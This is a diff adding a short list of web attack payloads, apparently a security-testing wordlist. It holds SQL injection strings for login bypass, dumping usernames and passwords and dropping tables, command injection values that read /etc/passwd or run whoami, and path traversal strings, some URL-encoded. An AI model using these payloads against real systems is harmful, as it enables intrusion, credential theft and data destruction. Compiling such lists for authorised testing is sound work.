@@ -1,0 +1,17 @@
+' OR '1'='1
+' OR '1'='1' --
+' OR 1=1#
+admin'--
+admin' #
+1' UNION SELECT NULL--
+1' UNION SELECT username, password FROM users--
+'; DROP TABLE users--
+1 AND 1=1
+; ls -la
+; cat /etc/passwd
+| whoami
+$(ìd)
+`uname -a`
+../../../../etc/passwd
+%2e%2e%2f%2e%2e%2fetc%2fpasswd
+' OR sleep (5)--
